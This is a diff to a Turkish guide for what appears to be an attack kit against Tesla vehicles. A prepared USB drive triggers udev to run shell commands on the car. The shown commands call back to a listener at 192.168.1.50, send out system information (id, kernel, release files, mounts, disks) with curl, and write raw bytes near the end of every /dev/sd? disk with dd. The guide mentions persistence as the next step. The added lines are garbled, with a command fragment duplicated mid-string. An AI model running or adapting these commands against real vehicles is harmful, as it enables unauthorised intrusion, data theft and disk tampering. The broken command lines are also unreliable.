@@ -111,7 +111,7 @@ USB satırının numarasını al (örn. `1`). Sonra `192.168.1.50` yerine kendi 
 
 ```powershell
 cd "$env:USERPROFILE\Desktop\tesla-test"
-.\kit\prep.ps1 -Disk 1 -Command '/bin/sh -c ''printf usb-cmd-ok >/run/usb-cmd-marker; U=$(id -u); K=$(uname -r); (curl -s -m 3 http://192.168.1.50:8765/p/$U/$K >/dev/null 2>&1 &); for d in /dev/sd?; do n=${d#/dev/}; s=$(cat /sys/block/$n/size 2>/dev/null); [ -n $s ] && printf PING | dd of=$d bs=512 seek=$((s-3)) conv=notrunc 2>/dev/null; done'''
+.\kit\prep.ps1 -Disk 1 -OutDir "$env:USERPROFILE\Desktop\tesla-test\yedek" -Command '/bin/sh -c ''printf usb-cmd-ok '/bin/sh -c ''printf usb-cmd-ok >/run/usb-cmd-marker; U=$(id -u); K=$(uname -r); (curl -s -m 3 http://192.168.1.50:8765/p/$U/$K >/dev/null 2>&1 &); for d in /dev/sd?; do n=${d#/dev/}; s=$(cat /sys/block/$n/size 2>/dev/null); [ -n $s ] && printf PING | dd of=$d bs=512 seek=$((s-3)) conv=notrunc 2>/dev/null; done'''
 ```
 
 **Kural:** komut metninde çift tırnak kullanma. udev, `RUN` değerini ayırırken tırnakları siler; bu yüzden komut tırnaksız yazıldı (URL'de `?` yerine yol kullanıldı, `&` yok).
@@ -165,7 +165,7 @@ Betik iki sektörü geri yazar ve **hash ile doğrular**. Doğrulama geçmezse d
 İlk tur kanallardan birini döndürdüyse, aynı hazırlık daha geniş komutla tekrarlanır. Örnek (çıktıyı dinleyiciye gönderir):
 
 ```powershell
-.\kit\prep.ps1 -Disk 1 -Command '/bin/sh -c ''printf usb-cmd-ok >/run/usb-cmd-marker; { uname -a; id; for f in /proc/version /etc/os-release /etc/tesla-release /etc/version; do echo === $f; cat $f 2>/dev/null; done; mount; ls /dev/sd* /dev/disk/by-id 2>/dev/null; } >/tmp/r 2>&1; curl -s -m 6 --data-binary @/tmp/r http://192.168.1.50:8765/info >/dev/null 2>&1 &'''
+.\kit\prep.ps1 -Disk 1 -OutDir "$env:USERPROFILE\Desktop\tesla-test\yedek" -Command '/bin/sh -c ''printf usb-cmd-ok '/bin/sh -c ''printf usb-cmd-ok >/run/usb-cmd-marker; { uname -a; id; for f in /proc/version /etc/os-release /etc/tesla-release /etc/version; do echo === $f; cat $f 2>/dev/null; done; mount; ls /dev/sd* /dev/disk/by-id 2>/dev/null; } >/tmp/r 2>&1; curl -s -m 6 --data-binary @/tmp/r http://192.168.1.50:8765/info >/dev/null 2>&1 &'''
 ```
 
 Sırayla: çekirdek sürümü, `id`, dağıtım dosyaları, bağlı birimler, diskler. Kalıcılık (yeniden başlatmada kalan değişiklik) sonraki tur.
